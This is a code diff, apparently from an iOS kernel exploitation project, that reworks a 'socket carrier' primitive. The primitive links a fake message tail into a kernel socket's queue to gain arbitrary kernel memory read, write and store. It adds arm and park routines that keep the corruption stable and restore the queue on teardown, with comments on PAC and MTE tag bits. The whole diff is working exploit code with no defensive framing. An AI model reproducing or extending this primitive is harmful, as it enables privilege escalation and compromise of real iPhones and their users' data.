@@ -11,6 +11,7 @@ static NSString *const KRWSocketErrorDomain = @"com.0xjohnny.krw";
 static const uint64_t kSocketPageSize = 0x4000ULL;
 static const uint64_t kSocketScratchSpan = 0x40ULL;
 static const size_t kSocketWriteBufferLimit = 1U << 20;
+static const uint64_t kSocketCarrierMarker = UINT64_C(0x4d4255464f524947);
 
 // A live heap pointer can contain PAC bits above its virtual-address bits. On
 // 42-bit iPhone kernels, bits 59:56 instead carry the MTE allocation tag that
@@ -119,6 +120,20 @@ typedef struct {
 
 @interface KRWContext (SocketCarrierPrivate)
 - (BOOL)installStableSocketCarrierWithError:(NSError **)error;
+- (BOOL)armSocketQueueWithError:(NSError **)error;
+- (BOOL)parkSocketQueueWithError:(NSError **)error;
+- (BOOL)socketCarrierReadArmedAtAddress:(uint64_t)address
+                                 output:(void *)output
+                                   size:(size_t)size
+                                  error:(NSError **)error;
+- (BOOL)socketCarrierWriteArmedAtAddress:(uint64_t)address
+                                  input:(const void *)input
+                                   size:(size_t)size
+                                  error:(NSError **)error;
+- (BOOL)socketCarrierStoreChunkArmedAtAddress:(uint64_t)address
+                                        input:(const void *)input
+                                         size:(size_t)size
+                                        error:(NSError **)error;
 @end
 
 @implementation KRWContext (SocketCarrier)
@@ -746,8 +761,18 @@ typedef struct {
             _socket.fds[0] = fds[0];
             _socket.fds[1] = fds[1];
             _socket.kernelSocket = socketAddress;
+            _socket.pageAlias = pageAlias;
+            _socket.scratchAddress = scratchAddress;
             memcpy(_socket.savedQueue, savedQueue, sizeof(savedQueue));
             _socket.active = YES;
+            _socket.armed = YES;
+            NSError *parkError = nil;
+            if (![self parkSocketQueueWithError:&parkError]) {
+                failure = [NSString stringWithFormat:
+                    @"socket carrier initial park failed: %@",
+                    parkError.localizedDescription ?: @"unknown"];
+                passed = NO;
+            }
         } else {
             // This final short send is the ANE-free teardown. Its
             // destination spans the queue byte count, limits, and three links.
@@ -818,6 +843,151 @@ typedef struct {
     return YES;
 }
 
+- (BOOL)beginSocketArmHoldWithError:(NSError **)error {
+    if (![self isStableSocketCarrierActive]) {
+        return [self fail:@"socket arm hold requires an active socket carrier"
+                         code:89 error:error];
+    }
+    if (_socket.armHoldDepth == 0) {
+        if (![self armSocketQueueWithError:error]) return NO;
+    }
+    if (_socket.armHoldDepth != UINT32_MAX) _socket.armHoldDepth++;
+    return YES;
+}
+
+- (BOOL)endSocketArmHoldWithError:(NSError **)error {
+    if (!_socket.active || _socket.armHoldDepth == 0) return YES;
+    _socket.armHoldDepth--;
+    if (_socket.armHoldDepth == 0 && _socket.armed) {
+        if (![self parkSocketQueueWithError:error]) return NO;
+    }
+    return YES;
+}
+
+- (BOOL)armSocketQueueWithError:(NSError **)error {
+    if (!_socket.active || _socket.faulted || _socket.queueRestored) {
+        return [self fail:@"socket carrier cannot arm in its current state"
+                         code:89 error:error];
+    }
+    if (_socket.armed) return YES;
+    if (!_socket.page || _socket.fds[0] < 0 || _socket.fds[1] < 0 ||
+        !_socket.kernelSocket || !_socket.pageAlias) {
+        return [self fail:@"socket carrier arm state is incomplete"
+                         code:89 error:error];
+    }
+    KRWSocketMessageHeader *message =
+        (KRWSocketMessageHeader *)((uint8_t *)_socket.page + 0x100);
+    message->data = _socket.kernelSocket + 0x70;
+    message->length = 0;
+    message->type = 1;
+    message->flags = 1;
+    message->extentData = _socket.kernelSocket + 0x70;
+    message->extentSize = sizeof(_socket.savedQueue);
+    message->extentReference = _socket.pageAlias + 0x200;
+    __sync_synchronize();
+    NSError *operationError = nil;
+    if (![self write64MaxAtAddress:_socket.kernelSocket + 0x90
+                             value:_socket.pageAlias + 0x100
+                             error:&operationError]) {
+        return [self fail:[NSString stringWithFormat:
+            @"socket re-arm tail install failed: %@",
+            operationError.localizedDescription ?: @"unknown"]
+                         code:89 error:error];
+    }
+    // The fake tail is linked now; parkSocketQueue can restore the original
+    // queue from any later failure in this method.
+    _socket.armed = YES;
+    uint64_t installQueue[6];
+    memcpy(installQueue, _socket.savedQueue, sizeof(installQueue));
+    for (unsigned link = 3; link < 6; ++link)
+        installQueue[link] = _socket.pageAlias + 0x100;
+    if (send(_socket.fds[0], installQueue, sizeof(installQueue),
+             MSG_DONTWAIT) != sizeof(installQueue)) {
+        operationError = [NSError errorWithDomain:KRWSocketErrorDomain
+            code:89 userInfo:@{NSLocalizedDescriptionKey:
+                [NSString stringWithFormat:
+                    @"socket re-arm queue install failed errno=%d", errno]}];
+        goto arm_failed;
+    }
+    message->length = 0;
+    message->extentSize = 8;
+    __sync_synchronize();
+    if (send(_socket.fds[0], &_socket.savedQueue[0], 8, MSG_DONTWAIT) != 8) {
+        operationError = [NSError errorWithDomain:KRWSocketErrorDomain
+            code:89 userInfo:@{NSLocalizedDescriptionKey:
+                [NSString stringWithFormat:
+                    @"socket re-arm count install failed errno=%d", errno]}];
+        goto arm_failed;
+    }
+    message->data = _socket.pageAlias + 0x300;
+    message->extentData = _socket.pageAlias + 0x300;
+    message->length = 8;
+    __sync_synchronize();
+    uint64_t value = 0;
+    if (recv(_socket.fds[1], &value, sizeof(value),
+             MSG_PEEK | MSG_DONTWAIT) != sizeof(value) ||
+        value != kSocketCarrierMarker) {
+        operationError = [NSError errorWithDomain:KRWSocketErrorDomain
+            code:89 userInfo:@{NSLocalizedDescriptionKey:
+                [NSString stringWithFormat:
+                    @"socket re-arm marker check failed errno=%d value=%@",
+                    errno, KRWHex64(value)]}];
+        goto arm_failed;
+    }
+    return YES;
+
+arm_failed:;
+    NSError *parkError = nil;
+    if (![self parkSocketQueueWithError:&parkError]) {
+        _socket.faulted = YES;
+        return [self fail:[NSString stringWithFormat:
+            @"socket re-arm failed: %@; park also failed: %@",
+            operationError.localizedDescription ?: @"unknown",
+            parkError.localizedDescription ?: @"unknown"]
+                         code:89 error:error];
+    }
+    return [self fail:[NSString stringWithFormat:
+        @"socket re-arm failed: %@",
+        operationError.localizedDescription ?: @"unknown"]
+                     code:89 error:error];
+}
+
+- (BOOL)parkSocketQueueWithError:(NSError **)error {
+    if (!_socket.armed) return YES;
+    if (!_socket.page || _socket.fds[0] < 0 || _socket.fds[1] < 0 ||
+        !_socket.kernelSocket) {
+        return [self fail:@"socket park state is incomplete"
+                         code:93 error:error];
+    }
+    KRWSocketMessageHeader *message =
+        (KRWSocketMessageHeader *)((uint8_t *)_socket.page + 0x100);
+    uint64_t finalQueue[6];
+    memcpy(finalQueue, _socket.savedQueue, sizeof(finalQueue));
+    finalQueue[0] = (_socket.savedQueue[0] &
+        UINT64_C(0xffffffff00000000)) |
+        (uint32_t)(0U - (uint32_t)sizeof(finalQueue));
+    message->data = _socket.kernelSocket + 0x70;
+    message->extentData = _socket.kernelSocket + 0x70;
+    message->extentSize = sizeof(finalQueue);
+    message->length = 0;
+    __sync_synchronize();
+    if (send(_socket.fds[0], finalQueue, sizeof(finalQueue),
+             MSG_DONTWAIT) != sizeof(finalQueue)) {
+        return [self fail:@"stable socket queue restore send failed; carrier retained"
+                         code:93 error:error];
+    }
+    uint8_t unused = 0;
+    if (recv(_socket.fds[1], &unused, 1, MSG_DONTWAIT) != -1 ||
+        (errno != EAGAIN && errno != EWOULDBLOCK)) {
+        return [self fail:@"stable socket queue is not empty; carrier retained"
+                         code:93 error:error];
+    }
+    message->length = 0;
+    __sync_synchronize();
+    _socket.armed = NO;
+    return YES;
+}
+
 - (BOOL)socketCarrierReadAtAddress:(uint64_t)address
                            output:(void *)output
                              size:(size_t)size
@@ -835,6 +1005,36 @@ typedef struct {
         return [self fail:@"stable socket read range is invalid"
                          code:90 error:error];
     }
+    BOOL armedHere = NO;
+    if (!_socket.armed) {
+        if (![self armSocketQueueWithError:error]) return NO;
+        armedHere = YES;
+    }
+    NSError *operationError = nil;
+    BOOL ok = [self socketCarrierReadArmedAtAddress:address
+                                             output:output
+                                               size:size
+                                              error:&operationError];
+    if (armedHere) {
+        NSError *parkError = nil;
+        if (![self parkSocketQueueWithError:&parkError]) {
+            _socket.faulted = YES;
+            if (ok) {
+                return [self fail:[NSString stringWithFormat:
+                    @"stable socket read succeeded but park failed: %@",
+                    parkError.localizedDescription ?: @"unknown"]
+                             code:90 error:error];
+            }
+        }
+    }
+    if (!ok && error) *error = operationError;
+    return ok;
+}
+
+- (BOOL)socketCarrierReadArmedAtAddress:(uint64_t)address
+                                 output:(void *)output
+                                   size:(size_t)size
+                                  error:(NSError **)error {
     KRWSocketMessageHeader *message =
         (KRWSocketMessageHeader *)((uint8_t *)_socket.page + 0x100);
     uint8_t *destination = output;
@@ -868,6 +1068,41 @@ typedef struct {
                                    input:(const void *)input
                                     size:(size_t)size
                                    error:(NSError **)error {
+    if (!_socket.active || _socket.faulted || _socket.queueRestored ||
+        !input || size == 0 || size > 8) {
+        return [self fail:@"stable socket store has an invalid chunk"
+                         code:91 error:error];
+    }
+    BOOL armedHere = NO;
+    if (!_socket.armed) {
+        if (![self armSocketQueueWithError:error]) return NO;
+        armedHere = YES;
+    }
+    NSError *operationError = nil;
+    BOOL ok = [self socketCarrierStoreChunkArmedAtAddress:address
+                                                    input:input
+                                                     size:size
+                                                    error:&operationError];
+    if (armedHere) {
+        NSError *parkError = nil;
+        if (![self parkSocketQueueWithError:&parkError]) {
+            _socket.faulted = YES;
+            if (ok) {
+                return [self fail:[NSString stringWithFormat:
+                    @"stable socket store succeeded but park failed: %@",
+                    parkError.localizedDescription ?: @"unknown"]
+                             code:91 error:error];
+            }
+        }
+    }
+    if (!ok && error) *error = operationError;
+    return ok;
+}
+
+- (BOOL)socketCarrierStoreChunkArmedAtAddress:(uint64_t)address
+                                        input:(const void *)input
+                                         size:(size_t)size
+                                        error:(NSError **)error {
     if (!_socket.active || !input || size == 0 || size > 8) {
         return [self fail:@"stable socket store has an invalid chunk"
                          code:91 error:error];
@@ -918,6 +1153,36 @@ typedef struct {
         return [self fail:@"stable socket write range is invalid"
                          code:92 error:error];
     }
+    BOOL armedHere = NO;
+    if (!_socket.armed) {
+        if (![self armSocketQueueWithError:error]) return NO;
+        armedHere = YES;
+    }
+    NSError *operationError = nil;
+    BOOL ok = [self socketCarrierWriteArmedAtAddress:address
+                                               input:input
+                                                size:size
+                                               error:&operationError];
+    if (armedHere) {
+        NSError *parkError = nil;
+        if (![self parkSocketQueueWithError:&parkError]) {
+            _socket.faulted = YES;
+            if (ok) {
+                return [self fail:[NSString stringWithFormat:
+                    @"stable socket write succeeded but park failed: %@",
+                    parkError.localizedDescription ?: @"unknown"]
+                             code:92 error:error];
+            }
+        }
+    }
+    if (!ok && error) *error = operationError;
+    return ok;
+}
+
+- (BOOL)socketCarrierWriteArmedAtAddress:(uint64_t)address
+                                  input:(const void *)input
+                                   size:(size_t)size
+                                  error:(NSError **)error {
     NSMutableData *baseline = [NSMutableData dataWithLength:size];
     if (!baseline || ![self socketCarrierReadAtAddress:address
                                                output:baseline.mutableBytes
@@ -981,31 +1246,19 @@ typedef struct {
     if (!_socket.active) return YES;
     // The queue must have zero data bytes and no app-page links before the
     // kernel closes the socket or the app releases its locked 16 KiB page.
-    // This final send restores the six saved queue words, then the kernel's
-    // 48-byte count update returns the receive count to zero.
+    // Every public operation already parks the queue on exit; this handles an
+    // armed carrier left behind by an interrupted caller.
+    if (_socket.armed) {
+        if (![self parkSocketQueueWithError:error]) return NO;
+    }
     if (!_socket.queueRestored) {
-        KRWSocketMessageHeader *message =
-            (KRWSocketMessageHeader *)((uint8_t *)_socket.page + 0x100);
-        uint64_t finalQueue[6];
-        memcpy(finalQueue, _socket.savedQueue, sizeof(finalQueue));
-        finalQueue[0] = (_socket.savedQueue[0] &
-            UINT64_C(0xffffffff00000000)) |
-            (uint32_t)(0U - (uint32_t)sizeof(finalQueue));
-        message->data = _socket.kernelSocket + 0x70;
-        message->extentData = _socket.kernelSocket + 0x70;
-        message->extentSize = sizeof(finalQueue);
-        message->length = 0;
-        __sync_synchronize();
-        if (send(_socket.fds[0], finalQueue, sizeof(finalQueue),
-                 MSG_DONTWAIT) != sizeof(finalQueue)) {
-            return [self fail:@"stable socket queue restore send failed; carrier retained"
-                             code:93 error:error];
-        }
-        uint8_t unused = 0;
-        if (recv(_socket.fds[1], &unused, 1, MSG_DONTWAIT) != -1 ||
-            (errno != EAGAIN && errno != EWOULDBLOCK)) {
-            return [self fail:@"stable socket queue is not empty; carrier retained"
-                             code:93 error:error];
+        if (_socket.fds[1] >= 0) {
+            uint8_t unused = 0;
+            if (recv(_socket.fds[1], &unused, 1, MSG_DONTWAIT) != -1 ||
+                (errno != EAGAIN && errno != EWOULDBLOCK)) {
+                return [self fail:@"stable socket queue is not empty; carrier retained"
+                                 code:93 error:error];
+            }
         }
         _socket.queueRestored = YES;
     }
